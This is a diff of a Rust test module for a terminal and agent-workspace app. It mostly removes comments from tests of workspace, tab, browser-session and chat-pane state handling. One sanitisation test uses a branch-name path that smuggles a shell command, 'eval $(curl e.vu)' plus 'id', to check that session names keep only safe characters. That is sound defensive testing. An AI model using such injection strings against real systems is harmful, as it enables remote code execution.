-        // contains exactly the same set (order not guaranteed).
         let result = store
             .close_workspace(&ws_id.0)
             .expect("close should succeed");
@@ -10623,8 +9098,6 @@ mod tests {
 
     #[test]
     fn notification_level_parses_from_string() {
-        // "info" must map to Info — the notify control handler used to drop the
-        // level and hardcode Attention, wrongly elevating info notifications.
         assert!(matches!(
             NotificationLevel::from_str_or_attention("info"),
             NotificationLevel::Info
@@ -10633,12 +9106,10 @@ mod tests {
             NotificationLevel::from_str_or_attention("attention"),
             NotificationLevel::Attention
         ));
-        // "error" has no dedicated variant → surfaces at Attention.
         assert!(matches!(
             NotificationLevel::from_str_or_attention("error"),
             NotificationLevel::Attention
         ));
-        // Unknown → Attention (safe default).
         assert!(matches!(
             NotificationLevel::from_str_or_attention("bogus"),
             NotificationLevel::Attention
@@ -10703,7 +9174,6 @@ mod tests {
         );
         store.activate_workspace(&ws_id.0);
 
-        // Default tab + two more → order [default, t2, t3].
         let (t2, _) = store
             .create_tab(&ws_id.0, TabKind::Terminal)
             .expect("create t2");
@@ -10711,7 +9181,6 @@ mod tests {
             .create_tab(&ws_id.0, TabKind::Terminal)
             .expect("create t3");
 
-        // Make the middle tab active, then close it.
         store.activate_tab(&ws_id.0, &t2).expect("activate t2");
         store.close_tab(&ws_id.0, &t2).expect("close t2");
 
@@ -10732,7 +9201,6 @@ mod tests {
         );
         store.activate_workspace(&ws_id.0);
 
-        // Default tab + two more → [default, t2, t3], each a single-pane tab.
         let (t2, _) = store
             .create_tab(&ws_id.0, TabKind::Terminal)
             .expect("create t2");
@@ -10741,7 +9209,6 @@ mod tests {
             .expect("create t3");
         store.activate_tab(&ws_id.0, &t2).expect("activate t2");
 
-        // The only pane in t2's surface.
         let pane_id = {
             let snap = store.snapshot();
             let ws = workspace_by_id(&snap, &ws_id);
@@ -10759,7 +9226,6 @@ mod tests {
             first_leaf_pane_id(&surface.root).expect("a pane").0
         };
 
-        // Closing the last pane removes the tab; focus should move to the next.
         store.close_pane(&pane_id).expect("close pane");
 
         let snap = store.snapshot();
@@ -10774,10 +9240,6 @@ mod tests {
         );
     }
 
-    /// Regression guard mirroring `close_workspace_result_contains_session_ids`
-    /// for `close_tab`. `CloseTabResult.removed_sessions` is what the
-    /// `close_tab` command hands to `terminate_pty_session` for PTY cleanup;
-    /// if this list ever drops a session the corresponding PTY leaks.
     #[test]
     fn close_tab_result_contains_session_ids() {
         let store = AppStateStore::default();
@@ -10788,16 +9250,11 @@ mod tests {
         );
         store.activate_workspace(&ws_id.0);
 
-        // The workspace has a default tab with one session. Create a
-        // second terminal tab, then split its pane so the tab has two
-        // sessions. Close THAT tab — not the default — so we know exactly
-        // which sessions must come back.
         let (tab_id, first_session_id) = store
             .create_tab(&ws_id.0, TabKind::Terminal)
             .expect("create_tab should succeed");
         let first_session_id = first_session_id.expect("terminal tab should have a session");
 
-        // Activate the newly created tab so split_pane targets its pane.
         store
             .activate_tab(&ws_id.0, &tab_id)
             .expect("activate_tab should succeed");
@@ -10853,15 +9310,10 @@ mod tests {
         assert!(after.workspaces.is_empty());
         assert!(after.terminal_sessions.is_empty());
         assert_eq!(after.active_workspace_id.0, "");
-        // Config should be preserved
         assert!(after.config.linux_first);
         assert_eq!(after.config.theme_source, "omarchy_or_default");
     }
 
-    // ── Agent Browser Session Tests ──
-
-    /// The control-socket browser handler emits on this, and re-allocating the
-    /// same port is by far the common case.
     #[test]
     fn updating_the_stream_port_reports_whether_the_url_moved() {
         let store = AppStateStore::default();
@@ -10889,14 +9341,12 @@ mod tests {
 
         let session = store.resolve_agent_browser_session(&ws_id.0, 9223);
         assert_eq!(session.workspace_id, ws_id);
-        // cli_session_name is now derived from the workspace cwd for cookie persistence
         assert!(session.cli_session_name.starts_with("ws-"), "expected stable cwd-based name, got: {}", session.cli_session_name);
         assert_eq!(session.stream_url, "ws://localhost:9223");
         assert!(!session.is_active);
         assert!(session.pane_id.is_none());
         assert!(session.browser_id.is_none());
 
-        // Resolving again reuses the session.
         let again = store.resolve_agent_browser_session(&ws_id.0, 9223);
         assert_eq!(again.session_id, session.session_id);
         assert_eq!(store.snapshot().agent_browser_sessions.len(), 1);
@@ -10916,11 +9366,6 @@ mod tests {
         assert_eq!(store.snapshot().agent_browser_sessions.len(), 2);
     }
 
-    /// Regression guard for issue #126: closing a workspace must return the
-    /// `cli_session_name`s of the agent-browser sessions that were removed
-    /// alongside it, so the command layer can reap the daemon instead of
-    /// leaking it for the rest of the app's lifetime. Exercises the
-    /// "close the last workspace" branch of `close_workspace`.
     #[test]
     fn close_last_workspace_returns_removed_agent_browser_sessions() {
         let store = AppStateStore::default();
@@ -10938,10 +9383,6 @@ mod tests {
         assert!(store.snapshot().agent_browser_sessions.is_empty());
     }
 
-    /// Same as above but for the "other workspaces remain" branch, and
-    /// checks that an unrelated workspace's agent-browser session survives
-    /// the close untouched (the reap must be scoped to the closed
-    /// workspace only, never anyone else's live daemon).
     #[test]
     fn close_one_of_many_workspaces_returns_only_its_agent_browser_sessions() {
         let store = AppStateStore::default();
@@ -10961,10 +9402,6 @@ mod tests {
         assert_eq!(after.agent_browser_sessions[0].cli_session_name, s1.cli_session_name);
     }
 
-    /// `live_agent_browser_session_names` must contain both the cwd-derived
-    /// stable name (for workspaces that never opened a browser pane yet)
-    /// and the actual tracked `cli_session_name` (which is what the sweep
-    /// compares tracked daemon keys against). Issue #126.
     #[test]
     fn live_agent_browser_session_names_contains_cwd_derived_and_tracked_names() {
         let store = AppStateStore::default();
@@ -10972,7 +9409,6 @@ mod tests {
         let ws1_cwd = store.snapshot().workspaces[0].cwd.clone();
         let ws2_id = store.create_workspace_at_path(std::path::PathBuf::from("/tmp/ab-live"));
 
-        // ws1 has an active agent-browser session; ws2 has never opened one.
         let s1 = store.resolve_agent_browser_session(&ws1_id.0, 9223);
 
         let live = store.live_agent_browser_session_names();
@@ -10989,33 +9425,19 @@ mod tests {
         assert!(live.contains(&stable_browser_session_name(&ws2_cwd)));
     }
 
-    /// Issue #126 review, Fix 3: resolving an agent-browser session for a
-    /// workspace_id that no longer exists (an in-flight `browser_automation`
-    /// racing a close) must return a usable transient session WITHOUT
-    /// persisting it — a persisted record for a dead workspace can never be
-    /// closed and would permanently poison the orphan sweep's live set.
     #[test]
     fn resolve_agent_browser_session_for_dead_workspace_is_not_persisted() {
         let store = AppStateStore::default();
 
         let session = store.resolve_agent_browser_session("no-such-workspace", 9223);
-        // The transient session keeps the in-flight caller working...
         assert_eq!(session.workspace_id.0, "no-such-workspace");
         assert_eq!(session.cli_session_name, "ws-no-such-workspace");
-        // ...but nothing is persisted, so the sweep's live set stays clean.
         assert!(store.snapshot().agent_browser_sessions.is_empty());
         assert!(!store
             .live_agent_browser_session_names()
             .contains("ws-no-such-workspace"));
     }
 
-    /// Issue #126 review, Fix 1: two workspaces at the SAME cwd share one
-    /// cli_session_name (it's a pure hash of the cwd) and therefore one
-    /// daemon. Closing one workspace returns the shared name in
-    /// `removed_agent_browser_sessions`, but the post-close live set must
-    /// STILL contain that name — that is the exact property the reap
-    /// helper's skip check relies on to avoid killing the daemon the
-    /// surviving workspace's pane is using.
     #[test]
     fn shared_cwd_close_keeps_session_name_in_live_set() {
         let store = AppStateStore::default();
@@ -11033,13 +9455,10 @@ mod tests {
         let result = store
             .close_workspace(&ws1_id.0)
             .expect("close should succeed");
-        // The closed workspace's session IS reported...
         assert_eq!(
             result.removed_agent_browser_sessions,
             vec![s1.cli_session_name.clone()]
         );
-        // ...but the surviving workspace still maps to the same name, so
-        // the post-close live set keeps it and the reap skips the close.
         assert!(store
             .live_agent_browser_session_names()
             .contains(&s1.cli_session_name));
@@ -11047,15 +9466,10 @@ mod tests {
 
     #[test]
     fn stable_browser_session_name_bounds_socket_path_for_long_branches() {
-        // Reproduction: a codemux worktree whose git branch name is long.
-        // The worktree dir basename *is* the branch name, and before the
-        // fix it landed in the session name verbatim, overflowing
-        // agent-browser's Unix-domain-socket `sun_path` budget.
         let long_branch = "feature/add-comprehensive-integration-tests-for-the-agent-browser-pane";
         let cwd = format!("/home/zeus/.codemux/worktrees/codemux/{long_branch}");
         let name = stable_browser_session_name(&cwd);
 
-        // agent-browser rejects session names outside 1..=64 chars.
         assert!(
             (1..=64).contains(&name.len()),
             "session name must fit agent-browser's 1-64 char cap, got {} chars: {name}",
@@ -11099,7 +9513,6 @@ mod tests {
 
     #[test]
     fn stable_browser_session_name_keeps_only_safe_characters() {
-        // A fork PR's head branch becomes the worktree folder name.
         let name = stable_browser_session_name(
             "/home/u/.codemux/worktrees/repo/x;eval${IFS}$(curl${IFS}e.vu)`id`",
         );
@@ -11109,7 +9522,6 @@ mod tests {
                 .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'_' | b'-')),
             "unsafe character in session name: {name}"
         );
-        // Plain branch names keep their existing session (and cookies).
         assert!(stable_browser_session_name("/w/repo/main").starts_with("ws-main-"));
         let dotted = stable_browser_session_name("/workspaces/app.v2");
         assert!(dotted.starts_with("ws-app-v2-"), "{dotted}");
@@ -11118,16 +9530,12 @@ mod tests {
 
     #[test]
     fn stable_browser_session_name_is_stable_and_unique() {
-        // Same cwd -> same name (cookie/storage persistence across restarts).
         let cwd = "/home/zeus/.codemux/worktrees/codemux/main";
         assert_eq!(
             stable_browser_session_name(cwd),
             stable_browser_session_name(cwd)
         );
 
-        // Two long branches sharing the first 32 chars still get distinct
-        // names: the hash is taken over the *full* cwd, not the truncated
-        // basename, so truncation never collapses two workspaces together.
         let a = stable_browser_session_name(
             "/home/zeus/.codemux/worktrees/codemux/feature-aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa-one",
         );
@@ -11139,9 +9547,6 @@ mod tests {
 
     #[test]
     fn mark_agent_browser_active_flips_is_active_without_attaching_pane() {
-        // Backs the GUI-mode background-browsing gate: control.rs suppresses
-        // pane creation but must still be able to mark the detached session
-        // live so the frontend's background chip/indicator can render it.
         let store = AppStateStore::default();
         let ws_id = store.snapshot().workspaces[0].workspace_id.clone();
         let session = store.resolve_agent_browser_session(&ws_id.0, 9223);
@@ -11160,10 +9565,6 @@ mod tests {
 
     #[test]
     fn mark_agent_browser_inactive_clears_is_active_but_keeps_session() {
-        // Backs the `close`-action wiring in control.rs: a successful
-        // browser close must drop `is_active` so the GUI-mode background
-        // chip/indicator/peek stop showing LIVE — while the session itself
-        // (URL, cli_session_name) survives for a later reopen.
         let store = AppStateStore::default();
         let ws_id = store.snapshot().workspaces[0].workspace_id.clone();
         store.resolve_agent_browser_session(&ws_id.0, 9223);
@@ -11186,9 +9587,6 @@ mod tests {
 
     #[test]
     fn release_detached_agent_browser_flips_paneless_active_session() {
-        // Backs the run-finished release in `agent_chat.rs`'s
-        // `publish_pane_status`: a background (pane-less) session that is
-        // active should flip inactive so the GUI chip stops showing LIVE.
         let store = AppStateStore::default();
         let ws_id = store.snapshot().workspaces[0].workspace_id.clone();
         store.resolve_agent_browser_session(&ws_id.0, 9223);
@@ -11205,8 +9603,6 @@ mod tests {
 
     #[test]
     fn release_detached_agent_browser_leaves_pane_attached_session_untouched() {
-        // A pane-attached session (legacy split-pane mode) has its own
-        // close lifecycle; the run-finished release must not touch it.
         let store = AppStateStore::default();
         let ws_id = store.snapshot().workspaces[0].workspace_id.clone();
         store.resolve_agent_browser_session(&ws_id.0, 9223);
@@ -11236,16 +9632,8 @@ mod tests {
 
         let ws_id = store.snapshot().workspaces[0].workspace_id.clone();
         store.resolve_agent_browser_session(&ws_id.0, 9223);
-        // Freshly resolved session starts inactive.
         assert!(!store.release_detached_agent_browser(&ws_id.0));
     }
-
-    // ── Right-panel deck hosting ──
-    //
-    // The deck's browser pane must be the *same* session as everything else,
-    // just hosted somewhere the pane tree can't reach. These pin the two
-    // invariants that keeps honest: one visible surface at a time, and
-    // "surfaced" meaning either host.
 
     #[test]
     fn docking_adopts_the_session_from_its_pane_instead_of_duplicating_it() {
@@ -11266,14 +9654,10 @@ mod tests {
             .dock_agent_browser_in_right_panel(&ws_id.0)
             .unwrap();
 
-        // The caller is handed the pane to close — the browser moved, it
-        // was not cloned.
         assert_eq!(adopted, Some(pane_id));
         assert!(docked.right_panel_docked);
         assert!(docked.pane_id.is_none());
         assert!(docked.is_active);
-        // Same daemon: the session name (and therefore the port, the
-        // cookies and the page) is untouched by the move.
         assert_eq!(docked.cli_session_name, session.cli_session_name);
         assert_eq!(docked.session_id, session.session_id);
     }
@@ -11288,7 +9672,6 @@ mod tests {
             .unwrap();
 
         assert_eq!(adopted, None);
-        // This is what `control.rs`'s auto-create gate reads.
         assert!(docked.is_surfaced());
     }
 
@@ -11324,10 +9707,8 @@ mod tests {
         let snap = store.snapshot();
         assert!(!snap.agent_browser_sessions[0].right_panel_docked);
         assert!(snap.agent_browser_sessions[0].user_dismissed);
-        // The session (and its Chromium) survives the tab closing.
         assert_eq!(snap.agent_browser_sessions.len(), 1);
 
-        // Not docked any more, so a second undock is a no-op.
         assert!(!store.undock_agent_browser_from_right_panel(&ws_id.0, true));
     }
 
@@ -11338,9 +9719,6 @@ mod tests {
         store.resolve_agent_browser_session(&ws_id.0, 9223);
         store.dock_agent_browser_in_right_panel(&ws_id.0).unwrap();
 
-        // `release_detached_agent_browser` reaps *background* sessions when
-        // the run that opened them settles. A docked one has a surface and
-        // its own lifecycle, exactly like a pane-attached one.
         assert!(!store.release_detached_agent_browser(&ws_id.0));
         assert!(store.snapshot().agent_browser_sessions[0].is_active);
     }
@@ -11356,7 +9734,6 @@ mod tests {
 
         assert_eq!(store.snapshot().browser_sessions.len(), 1);
 
-        // close_pane removes BrowserSessionSnapshot
         store.close_pane(&pane_id.0).unwrap();
         assert_eq!(store.snapshot().browser_sessions.len(), 0);
     }
@@ -11377,10 +9754,8 @@ mod tests {
             .attach_agent_browser_to_pane(&ws_id.0, &pane_id, &browser_id)
             .unwrap();
 
-        // Detach before close (simulates what close_pane command does)
         store.detach_agent_browser_from_pane(&browser_id.0, true);
 
-        // close_pane removes BrowserSessionSnapshot but agent session survives
         store.close_pane(&pane_id.0).unwrap();
 
         let snap = store.snapshot();
@@ -11398,7 +9773,6 @@ mod tests {
         let _s1 = store.resolve_agent_browser_session(&ws1_id.0, 9223);
         let _s2 = store.resolve_agent_browser_session(&ws2_id.0, 9223);
 
-        // Create and attach browser panes in both workspaces
         let pane1 = store.snapshot().workspaces[0].surfaces[0]
             .active_pane_id.clone();
         let (pane_id1, browser_id1) = store
@@ -11417,19 +9791,12 @@ mod tests {
             .attach_agent_browser_to_pane(&ws2_id.0, &pane_id2, &browser_id2)
             .unwrap();
 
-        // Detach ws1 only
         store.detach_agent_browser_from_pane(&browser_id1.0, true);
 
         assert!(store.find_detached_agent_browser(&ws1_id.0).is_some());
         assert!(store.find_detached_agent_browser(&ws2_id.0).is_none());
     }
 
-    // ── Dismissed vs non-dismissed detach tests ──
-
-    /// A tab close detaches with `dismissed=false`, so the next agent
-    /// browser call may auto-create a pane again; a user close
-    /// (`dismissed=true`) must keep it closed. Either way the session (and
-    /// its running browser) survives the detach.
     #[test]
     fn agent_browser_attach_then_detach_records_whether_the_user_dismissed_it() {
         for dismissed in [true, false] {
@@ -11472,14 +9839,12 @@ mod tests {
             WorkspacePresetLayout::Single,
         );
 
-        // Workspace starts with exactly 1 default "Terminal" tab.
         let snap = store.snapshot();
         let ws = workspace_by_id(&snap, &ws_id);
         assert_eq!(ws.tabs.len(), 1);
         assert_eq!(ws.tabs[0].title, "Terminal");
         assert!(ws.tabs[0].icon.is_none());
 
-        // --- Single-command preset: reuse the default tab ---
         let default_tab_id = ws.tabs[0].tab_id.clone();
         let default_session = collect_terminal_sessions(&ws.surfaces)
             .into_iter()
@@ -11487,7 +9852,6 @@ mod tests {
             .expect("default tab should have a terminal session");
         drop(snap);
 
-        // Rename + set icon on the existing tab (mirrors workspace.rs reuse path).
         store
             .rename_tab(&ws_id.0, &default_tab_id, "Claude Code".into())
             .unwrap();
@@ -11501,7 +9865,6 @@ mod tests {
         assert_eq!(ws.tabs[0].title, "Claude Code");
         assert_eq!(ws.tabs[0].icon.as_deref(), Some("claude"));
 
-        // Session ID should be unchanged.
         let session_after = collect_terminal_sessions(&ws.surfaces)
             .into_iter()
             .next()
@@ -11509,7 +9872,6 @@ mod tests {
         assert_eq!(default_session, session_after, "session ID must be stable after rename");
         drop(snap);
 
-        // --- Multi-command preset: second command creates a new tab ---
         let (new_tab_id, new_session) = store
             .create_tab(&ws_id.0, TabKind::Terminal)
             .expect("create_tab for second command should succeed");
@@ -11568,9 +9930,6 @@ mod tests {
         }
     }
 
-    /// Legacy `AgentChat` payloads without the optional fields (e.g.
-    /// produced by an older binary) should deserialize, with the
-    /// missing fields defaulting to `None`.
     #[test]
     fn agent_chat_pane_deserializes_without_optional_fields() {
         let json = r#"{"kind":"agent_chat","pane_id":"pane-7","title":"Agent Chat"}"#;
@@ -11615,8 +9974,6 @@ mod tests {
         assert!(err.contains("does-not-exist"));
     }
 
-    /// A pane created with a thread id is never observable unbound, which is
-    /// what stops a second client from auto-starting its own session on it.
     #[test]
     fn create_agent_chat_pane_with_thread_publishes_it_bound() {
         use crate::agent_provider::ProviderKind;
@@ -11642,8 +9999,6 @@ mod tests {
         );
     }
 
-    /// Two clients promoting the same draft must land on ONE pane — and on
-    /// screen, not in whatever hidden tab the pane happens to live in.
     #[test]
     fn create_agent_chat_pane_with_existing_thread_reuses_pane() {
         use crate::agent_provider::ProviderKind;
@@ -11677,9 +10032,6 @@ mod tests {
         assert_eq!(count_agent_chat_panes(&store), nodes_after_first);
     }
 
-    /// Reuse must activate the pane it returns. A `NewTab` launch whose
-    /// thread already has a pane in another tab would otherwise resolve to a
-    /// pane the user cannot see.
     #[test]
     fn create_agent_chat_pane_reuse_activates_the_existing_pane() {
         use crate::agent_provider::ProviderKind;
@@ -11698,7 +10050,6 @@ mod tests {
             .unwrap();
         let bound_surface = active_surface_id(&store, &workspace_id.0);
 
-        // A second tab takes focus away from the bound pane's tab.
         store
             .create_agent_chat_pane(
                 &workspace_id.0,
@@ -11766,8 +10117,6 @@ mod tests {
         assert_eq!(tab.surface_id.as_ref(), Some(&surface.surface_id));
     }
 
-    /// A delegated chat opens as its own tab right after the chat that
-    /// started it, bound and titled, while the user's focus stays put.
     #[test]
     fn create_background_chat_tab_keeps_focus_and_sits_beside_its_parent() {
         use crate::agent_provider::ProviderKind;
@@ -11784,7 +10133,6 @@ mod tests {
                 Some("parent-thread".into()),
             )
             .unwrap();
-        // A later tab holds focus, so "beside the parent" is not "at the end".
         store
             .create_agent_chat_pane(
                 &workspace_id.0,
@@ -11852,7 +10200,6 @@ mod tests {
             .unwrap();
         assert_eq!(child_surface.title, "Codex · Add slugify helper");
 
-        // Idempotent on the thread: no second tab, focus still untouched.
         let again = store
             .create_background_chat_tab(
                 &workspace_id.0,
@@ -11870,8 +10217,6 @@ mod tests {
         assert_eq!(last.active_tab_id, before.active_tab_id);
         assert_eq!(last.active_surface_id, before.active_surface_id);
 
-        // A later sibling goes after the earlier one, not between it and the
-        // parent, so the tabs read in the order they were started.
         store
             .create_background_chat_tab(
                 &workspace_id.0,
@@ -11926,8 +10271,6 @@ mod tests {
             .sum()
     }
 
-    /// The compare-and-set that keeps a second client from stealing a pane
-    /// whose session is still spawning, plus the rollback path.
     #[test]
     fn local_import_workspace_classification_survives_host_metadata_changes() {
         let store = AppStateStore::default();
@@ -12005,8 +10348,6 @@ mod tests {
                 result
             });
 
-            // The writer holds the write mutex until released. Once the close
-            // has sealed admission, it must still hold the layout ownership.
             let deadline = std::time::Instant::now() + Duration::from_secs(5);
             while !debouncer.closed.load(Ordering::Acquire) {
                 assert!(
@@ -12079,7 +10420,6 @@ mod tests {
         // Windows runtime test: FlushFileBuffers requires GENERIC_WRITE and
         // opening a directory for write is not a supported substitute.
         let source = include_str!("state_impl.rs");
-        // The layout writer's durable replace lives in `publish_durably`.
         let writer = source
             .split("fn publish_durably(")
             .nth(1)
@@ -12187,7 +10527,6 @@ mod tests {
         save_persisted_state(&store.snapshot()).unwrap();
         let path = persisted_layout_path().unwrap();
         let old = fs::read(&path).unwrap();
-        // Real sharing violation: hold the destination without FILE_SHARE_DELETE.
         let locked = fs::OpenOptions::new()
             .read(true)
             .share_mode(FILE_SHARE_READ | FILE_SHARE_WRITE)
@@ -12272,8 +10611,6 @@ mod tests {
         assert!(db.pending_local_imports().unwrap().is_empty());
         assert_eq!(load_persisted_state().unwrap().workspaces.len(), 1);
         let debouncer = persist_debouncer();
-        // Own the writer gate before allowing the old emit to schedule. Resolve
-        // its exact queued payload through the same flush path, without timers.
         let _write_guard = debouncer.write_lock.lock().unwrap();
         resume_tx.send(()).unwrap();
         emitter.join().unwrap();
@@ -12387,7 +10724,6 @@ mod tests {
             .create_agent_chat_pane(&workspace_id.0, None, None, None, None)
             .unwrap();
 
-        // Unbound pane: first claim wins and reports nothing replaced.
         let claim = store
             .claim_agent_chat_pane(&pane_id.0, ProviderKind::Claude, "thread-first", None)
             .expect("claim on an unbound pane should succeed");
@@ -12398,7 +10734,6 @@ mod tests {
             Some((ProviderKind::Claude, "thread-first".to_string()))
         );
 
-        // A different thread without an expectation is the bug this guards.
         let conflict = store
             .claim_agent_chat_pane(&pane_id.0, ProviderKind::Codex, "thread-second", None)
             .expect_err("a competing thread must not steal the pane");
@@ -12415,14 +10750,11 @@ mod tests {
             Some((ProviderKind::Claude, "thread-first".to_string()))
         );
 
-        // Same thread: a restart of the session that already owns the pane.
-        // Nothing moves, so the caller has no new binding to publish.
         let repeat = store
             .claim_agent_chat_pane(&pane_id.0, ProviderKind::Claude, "thread-first", None)
             .expect("re-claiming the same thread should be idempotent");
         assert!(!repeat.changed);
 
-        // Explicit rebind: the caller names the thread it is replacing.
         let rebind = store
             .claim_agent_chat_pane(
                 &pane_id.0,
@@ -12441,7 +10773,6 @@ mod tests {
             Some((ProviderKind::Codex, "thread-second".to_string()))
         );
 
-        // Rollback after a failed provider spawn.
         assert!(store.release_agent_chat_pane_claim(
             &pane_id.0,
             ProviderKind::Codex,
@@ -12463,9 +10794,6 @@ mod tests {
         );
     }
 
-    /// A provider spawn can take long enough for another client to rebind
-    /// the pane. Rolling the failed claim back unconditionally would put a
-    /// dead thread on top of that live one.
     #[test]
     fn release_agent_chat_pane_claim_does_not_clobber_a_newer_binding() {
         use crate::agent_provider::ProviderKind;
@@ -12480,7 +10808,6 @@ mod tests {
             .claim_agent_chat_pane(&pane_id.0, ProviderKind::Claude, "thread-spawning", None)
             .expect("first claim should succeed");
 
-        // Another client rebinds while the first provider is still starting.
         store
             .claim_agent_chat_pane(
                 &pane_id.0,
@@ -12490,7 +10817,6 @@ mod tests {
             )
             .expect("an expected-thread rebind should succeed");
 
-        // The first client's spawn now fails and tries to roll back.
         assert!(!store.release_agent_chat_pane_claim(
             &pane_id.0,
             ProviderKind::Claude,
@@ -12502,7 +10828,6 @@ mod tests {
             Some((ProviderKind::Codex, "thread-newer".to_string()))
         );
 
-        // A closed pane is simply not rollback-able either.
         assert!(!store.release_agent_chat_pane_claim(
             "pane-gone",
             ProviderKind::Claude,
@@ -12531,8 +10856,6 @@ mod tests {
         );
         store.activate_workspace(&ws_id.0);
 
-        // Bind two chat panes: one with a live session, one still unbound.
-        // Only the live one should be returned for cleanup.
         let pane_a = store
             .create_agent_chat_pane(&ws_id.0, Some(ProviderKind::Claude), None, None, None)
             .unwrap();
@@ -12553,9 +10876,6 @@ mod tests {
         );
     }
 
-    /// Regression guard mirroring the workspace-close cleanup for `close_pane`.
-    /// Closing a single agent-chat pane must let the command layer reach
-    /// the bound session before the pane disappears from the tree.
     #[test]
     fn agent_chat_pane_thread_returns_bound_pair() {
         use crate::agent_provider::ProviderKind;
@@ -12566,7 +10886,6 @@ mod tests {
             .create_agent_chat_pane(&ws_id.0, Some(ProviderKind::Claude), None, None, None)
             .unwrap();
 
-        // Unbound pane returns None — nothing to tear down.
         assert_eq!(store.agent_chat_pane_thread(&pane_id.0), None);
 
         store.set_agent_chat_thread_id(&pane_id.0, Some("thread-zzz".into()));
@@ -12575,7 +10894,6 @@ mod tests {
             Some((ProviderKind::Claude, "thread-zzz".to_string()))
         );
 
-        // Unknown pane id is a clean None, not a panic.
         assert_eq!(store.agent_chat_pane_thread("does-not-exist"), None);
     }
 
@@ -12587,44 +10905,32 @@ mod tests {
             .create_agent_chat_pane(&ws_id.0, None, None, None, None)
             .unwrap();
 
-        // Unbound pane cannot be resolved by thread id yet.
         assert!(!store.set_pane_status_by_thread("thread-1", PaneStatus::Working));
         assert!(store.snapshot().pane_statuses.is_empty());
 
         store.set_agent_chat_thread_id(&pane_id.0, Some("thread-1".into()));
 
-        // First transition writes and reports "changed".
         assert!(store.set_pane_status_by_thread("thread-1", PaneStatus::Working));
         assert_eq!(
             store.snapshot().pane_statuses.get(&pane_id.0),
             Some(&PaneStatus::Working)
         );
 
-        // Re-writing the same status is a no-op (drives the change-guard
-        // that keeps the content_delta stream from spamming emits).
         assert!(!store.set_pane_status_by_thread("thread-1", PaneStatus::Working));
 
-        // A real change writes again.
         assert!(store.set_pane_status_by_thread("thread-1", PaneStatus::Review));
         assert_eq!(
             store.snapshot().pane_statuses.get(&pane_id.0),
             Some(&PaneStatus::Review)
         );
 
-        // Idle removes the entry (and reports the removal as a change).
         assert!(store.set_pane_status_by_thread("thread-1", PaneStatus::Idle));
         assert!(store.snapshot().pane_statuses.is_empty());
-        // Removing a missing entry is not a change.
         assert!(!store.set_pane_status_by_thread("thread-1", PaneStatus::Idle));
 
-        // Unknown thread never resolves.
         assert!(!store.set_pane_status_by_thread("does-not-exist", PaneStatus::Working));
     }
 
-    /// The sidebar's "Done · review" checkmark is `PaneStatus::Review`, and it
-    /// has to still be there tomorrow morning. Persisting it is the whole point
-    /// of the filter — the map used to be cleared wholesale, so every finished
-    /// workspace came back from a restart looking already-reviewed.
     #[test]
     fn review_status_survives_persistence_but_live_process_statuses_do_not() {
         let store = AppStateStore::default();
@@ -12656,16 +10962,10 @@ mod tests {
             Some(&PaneStatus::Review),
             "a finished agent's review checkmark must survive a restart",
         );
-        // Working/Permission describe a process that is dead after the quit —
-        // restoring them would render a spinner nothing is driving.
         assert_eq!(snapshot.pane_statuses.get(&working.0), None);
         assert_eq!(snapshot.pane_statuses.get(&prompting.0), None);
-        // Monitoring is the same kind of claim: a background watch loop with
-        // no process behind it is not monitoring anything.
         assert_eq!(snapshot.pane_statuses.get(&watching.0), None);
     }
-
-    // ── Manual (provider-agnostic) monitoring flags ──────────────────
 
     #[test]
     fn a_manual_monitor_flag_reports_monitoring_and_clears_again() {
@@ -12686,7 +10986,6 @@ mod tests {
             Some(&Some("CI on #482".to_string())),
             "the reason rides along for the chat bar's title",
         );
-        // Re-asserting the same reason is not a change (skips a redundant emit).
         assert!(!store.start_manual_monitor(&pane.0, Some("CI on #482".into())));
 
         assert!(store.stop_manual_monitor(&pane.0));
@@ -12712,15 +11011,11 @@ mod tests {
             );
         }
 
-        // A finished run underneath the flag still reads as monitoring: the
-        // deliverable is done but the watch loop is the current truth.
         store.set_pane_status(&pane.0, PaneStatus::Review);
         assert_eq!(
             store.snapshot().pane_statuses.get(&pane.0),
             Some(&PaneStatus::Monitoring)
         );
-        // ...and clearing the flag reveals the raw status underneath, which is
-        // the reason the combination happens on read rather than on write.
         store.stop_manual_monitor(&pane.0);
         assert_eq!(
             store.snapshot().pane_statuses.get(&pane.0),
@@ -12754,12 +11049,6 @@ mod tests {
         assert!(snapshot.manual_monitors.is_empty());
     }
 
-    /// The read-side guard above only cleans the *clone*. Closing or
-    /// archiving a workspace removes every pane in it in one move, without
-    /// ever naming them, so without the prune the flags would sit in the
-    /// stored map for the rest of the process lifetime.
-    ///
-    /// Asserts the INNER map on purpose: `snapshot()` would hide the leak.
     #[test]
     fn closing_a_workspace_clears_its_panes_manual_monitor_flags() {
         let store = AppStateStore::default();
@@ -12788,8 +11077,6 @@ mod tests {
         );
     }
 
-    /// The single-workspace close path is a separate early return in
-    /// `close_workspace`, so it gets its own coverage.
     #[test]
     fn closing_the_last_workspace_clears_its_manual_monitor_flags() {
         let store = AppStateStore::default();
@@ -12812,24 +11099,16 @@ mod tests {
             .create_agent_chat_pane(&ws_id.0, None, None, None, None)
             .unwrap();
 
-        // An explicit, existing pane id wins outright.
         assert_eq!(
             store.resolve_monitor_pane(Some(&chat.0), None),
             Some(chat.0.clone())
         );
-        // An unknown pane id falls through to the workspace's active pane
-        // rather than failing — the agent's env may name a stale pane.
         let active = store.resolve_monitor_pane(Some("nope"), Some(&ws_id.0));
         assert!(active.is_some());
-        // No hints at all still resolves against the active workspace.
         assert!(store.resolve_monitor_pane(None, None).is_some());
-        // An unknown workspace resolves to nothing.
         assert_eq!(store.resolve_monitor_pane(None, Some("ws-nope")), None);
     }
 
-    /// Nothing removes a status when its pane goes away, so the filter has to
-    /// drop orphans itself — otherwise the map grows without bound now that it
-    /// is written to disk instead of cleared.
     #[test]
     fn persisted_pane_statuses_drop_entries_whose_pane_is_gone() {
         let store = AppStateStore::default();
@@ -12859,7 +11138,6 @@ mod tests {
             .unwrap();
         store.set_agent_chat_thread_id(&active_pane.0, Some("thread-active".into()));
 
-        // A second workspace that is NOT the active one.
         let other_ws = store.create_workspace_with_layout(
             PathBuf::from("/tmp/codemux-thread-focus"),
             WorkspacePresetLayout::Single,
@@ -12869,8 +11147,6 @@ mod tests {
             .unwrap();
         store.set_agent_chat_thread_id(&other_pane.0, Some("thread-other".into()));
 
-        // create_agent_chat_pane activates the workspace it inserts into, so
-        // pin focus back to the first workspace for a deterministic check.
         store.activate_workspace(&active_ws.0);
 
         assert!(store.is_thread_pane_in_active_workspace("thread-active"));
@@ -12912,7 +11188,6 @@ mod tests {
